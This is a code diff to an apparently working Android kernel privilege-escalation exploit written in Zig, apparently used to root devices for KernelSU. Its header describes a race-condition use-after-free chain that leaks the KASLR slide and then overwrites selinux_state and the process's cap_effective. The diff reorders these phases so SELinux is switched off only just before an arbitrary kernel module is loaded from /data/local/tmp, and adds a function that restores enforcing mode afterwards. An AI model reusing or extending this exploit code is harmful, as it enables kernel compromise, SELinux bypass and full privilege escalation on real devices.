@@ -4,9 +4,10 @@
 //!   1. arm tracefs kprobes, fork -> child credential pointer (pcr probe)
 //!   2. leak stage(s): IPv6 TCP role-switch race -> dangling skb ->
 //!      pipe_buffer reclaim -> anon_pipe_buf_ops -> KASLR slide
-//!   3. enforce phase: final stage(s) with __sock_wfree on selinux_state
-//!   4. mb phase (only if cmdline carries module_blacklist=)
-//!   5. cap phase: final stage(s) with sock_rfree on cred->cap_effective
+//!   3. mb phase (only if cmdline carries module_blacklist=)
+//!   4. cap phase: final stage(s) with sock_rfree on cred->cap_effective
+//!   5. enforce phase: final stage(s) with __sock_wfree on selinux_state,
+//!      run right before LKM load and restored to enforcing=1 immediately after
 //!   6. load an arbitrary compatible LKM from /data/local/tmp/ksu.ko
 //!
 //! Failure semantics: once any attempt has morphed a listener (or the leak
@@ -75,6 +76,27 @@ fn quarantine(success: bool, msg: []const u8) noreturn {
 fn exitClean(code: u32) noreturn {
     root.cleanupTrace();
     sys.exit(code);
+}
+
+/// Put SELinux back into enforcing mode after the temporary permissive window
+/// used for finit_module.  KernelSU's late-load init already writes
+/// /sys/fs/selinux/enforce=1 on success; this best-effort selinuxfs write
+/// covers EEXIST/failed loads and verifies the final state so the device is
+/// never left globally permissive (a conspicuous and insecure side effect).
+fn restoreEnforce(changed: bool) void {
+    if (!changed) return;
+    if (root.readEnforce() catch true) {
+        log.print("[+] SELINUX_RESTORED enforce=1\n", .{});
+        return;
+    }
+    sys.writeFile("/sys/fs/selinux/enforce", "1") catch |err| {
+        log.eprint("[!] selinux enforce restore write failed err={s}\n", .{@errorName(err)});
+    };
+    if (root.readEnforce() catch false) {
+        log.print("[+] SELINUX_RESTORED enforce=1\n", .{});
+    } else {
+        log.print("[!] SELINUX_RESTORE_FAILED enforce!=1\n", .{});
+    }
 }
 
 const Phase = struct {
@@ -203,19 +225,7 @@ pub fn main() void {
     log.print("[+] P2_SLIDE slide={x}\n", .{slide});
     if (stop == .leak) quarantine(true, "stop_after_leak");
 
-    // ---- phase 1: clear SELinux enforcing --------------------------------
-    if (root.readEnforce() catch true) {
-        log.print("[*] phase enforce\n", .{});
-        if (!runPhase(.{ .mode = .enforce, .bias = 0, .mb_target = 0 }, cpus, filter, slide, cred)) {
-            quarantine(false, "enforce stages exhausted");
-        }
-        log.print("[+] ENFORCE_HIT\n", .{});
-        if (stop == .enforce) quarantine(true, "stop_after_enforce");
-    } else {
-        log.print("[i] enforce already 0\n", .{});
-    }
-
-    // ---- phase 2: clear module_blacklist if present ----------------------
+    // ---- phase 1: clear module_blacklist if present ----------------------
     const mb_ptr = root.readModuleBlacklistPtr() catch |err| {
         log.eprint("[-] mb pointer probe failed err={s}\n", .{@errorName(err)});
         quarantine(false, "mb probe failed");
@@ -230,13 +240,39 @@ pub fn main() void {
         log.print("[i] module_blacklist not set\n", .{});
     }
 
-    // ---- phase 3: cap_effective + LKM load --------------------------------
+    // ---- phase 2: cap_effective --------------------------------------------
     log.print("[*] phase cap\n", .{});
     if (!runPhase(.{ .mode = .cap, .bias = 1024, .mb_target = 0 }, cpus, filter, slide, cred)) {
         quarantine(false, "cap stages exhausted");
     }
     log.print("[+] CAPEFF_FULL uid={d}\n", .{ s.getuid() });
     if (stop == .cap) quarantine(true, "stop_after_cap");
+
+    // ---- phase 3: SELinux permissive, only for the LKM load ---------------
+    // Delay the global selinux_state.enforcing write until immediately before
+    // finit_module (it is only needed for the kernel_load_module SELinux
+    // check), and skip it completely when KernelSU is already live.  The
+    // window where /sys/fs/selinux/enforce reads 0 is therefore a few
+    // instructions/milliseconds instead of multiple race phases.
+    var enforce_changed = false;
+    if (!ksu.moduleLive()) {
+        if (root.readEnforce() catch true) {
+            log.print("[*] phase enforce\n", .{});
+            if (!runPhase(.{ .mode = .enforce, .bias = 0, .mb_target = 0 }, cpus, filter, slide, cred)) {
+                quarantine(false, "enforce stages exhausted");
+            }
+            log.print("[+] ENFORCE_HIT\n", .{});
+            enforce_changed = !(root.readEnforce() catch true);
+        } else {
+            log.print("[i] enforce already 0\n", .{});
+        }
+    } else {
+        log.print("[i] kernelsu already live; skipping SELinux permissive\n", .{});
+    }
+    if (stop == .enforce) {
+        restoreEnforce(enforce_changed);
+        quarantine(true, "stop_after_enforce");
+    }
 
     // Install /data/local/tmp/ksu.ko: any official or derivative LKM built
     // for a compatible kernel works, because symbols are resolved by name
@@ -258,6 +294,11 @@ pub fn main() void {
     // and such helpers register hot-path kprobes (e.g. invoke_syscall), which
     // shows up as system-wide CPU / battery drain.  Remove any stale helper
     // file from the device too if it is still there.
+
+    // Restore enforcing=1 even if the LKM load failed or hit EEXIST:
+    // KernelSU normally does this in its late-load init, but relying on that
+    // alone leaves the device globally permissive on load failure.
+    restoreEnforce(enforce_changed);
 
     // Hold every descriptor forever either way: the cap_eff stage has
     // already left hazardous kernel state behind.
